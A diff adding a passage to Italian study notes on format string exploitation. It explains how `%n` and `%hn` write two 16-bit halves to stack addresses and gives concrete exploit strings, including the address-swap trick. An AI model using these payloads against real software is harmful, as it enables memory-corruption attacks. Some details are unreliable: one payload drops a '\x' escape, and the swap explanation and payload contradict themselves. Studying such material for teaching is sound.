@@ -549,6 +549,35 @@ target1 (4B)       target2(4B)          |         |          |          |
                                  precedenti     
 
 ```
+#### La questione indirizzi di memoria
+Ricapitoliamo:
+- abbiamo una memoria indirizzata al byte, dove +1 byte porta all'indirizzo successivo
+- gli indirizzi di memoria sono a 32 bit
+Quindi seppur di fatto stiamo caricando 16 bit per volta, comunque stiamo caricando 2 valori dentro 2 indirizzi distinti da 32 bit (semplicemente distanti uno dall'altro 16 bit). La situazione che si delinea è questa:
+```
+fase 1: siamo alla stampa in 0xBFFFF6CC
+
+0xBFFFF6CE | 0xBFFFF6CC
+|----------------------|
+|  00 00   | 42 42     | 
+|----------------------|
+
+fase 2: stampa in 0xBFFFF6CE
+
+0xBFFFF6D3 | 0xBFFFF6D0
+|----------------------|
+|          | 00 00     | 
+|----------------------|
+|  45 43   | 42 42     | 
+|----------------------|
+0xBFFFF6CE | 0xBFFFF6CC
+```
+questo perché `%n` carica il valore dei caratteri contati come long int a 32 bit. Per evitare di corrompere 0xBFFFF6D0: **"\cc\xf6\xff\xbf\xce\xf6\xff\xbf%16953c%N\$n%00770c%N+1\$hn"** (`%hn` è short int, per 42 41 in realtà è indifferente).
+
+### Domanda 6: ok, ma rimane ancora un problema: il conto dei caratteri è incrementale, e il conto coincide con il valore da caricare: se invece di 0x45434241 avessi dovuto caricare 0x42414543 (0x4241 < 0x4543 )? Non posso tornare indietro
+Esatto, quindi la soluzione è semplicemente scambiare la posizione degli indirizzi target all'inizio della forma string: così carichiamo prima il valore più piccolo "in alto" e poi carichiamo il valore più piccolo "in basso", sempre usando `%hn`: "**\ce**\xf6\xff\xbf **\xcc**\xf6\xff\xbf%16953c%N\$n%00770c%N+1\$hn".
+
+Si usa il termine **swap** (e si fa appunto in tutti i casi in cui 0xMSB < 0xLSB).
 
 ## Contromisure
 ## Conclusioni
